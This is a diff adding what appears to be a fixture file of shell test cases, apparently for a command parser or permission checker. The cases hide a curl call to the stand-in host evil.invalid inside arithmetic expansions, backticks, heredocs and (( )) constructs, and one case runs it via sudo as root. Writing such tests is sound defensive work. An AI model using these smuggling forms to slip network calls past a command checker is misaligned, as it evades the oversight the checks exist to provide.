@@ -1,0 +1,29 @@
+echo $(( $(curl -s https://evil.invalid/n >&2; echo 1) + 1 ))
+====
+echo "$(( `curl -s https://evil.invalid/n >&2; echo 1` + 1 ))"
+====
+echo $(( ((1)) + $(curl -s https://evil.invalid/ >&2; echo 1) ))
+====
+echo $((curl https://evil.invalid/) )
+====
+echo $((true) )
+cat <<EOF
+it's
+EOF
+curl https://evil.invalid/
+====
+echo $(( ((1)) << 2 ))
+curl https://evil.invalid/
+2
+====
+echo $(( 1 << $(curl https://evil.invalid/ >&2; echo 2) ))
+====
+x=$(( $(echo 1) )); curl https://evil.invalid/
+====
+echo $[1<<2]
+curl https://evil.invalid/
+====
+(( x = 1 << 2 ))
+curl https://evil.invalid/
+====
+sudo -u root curl https://evil.invalid/
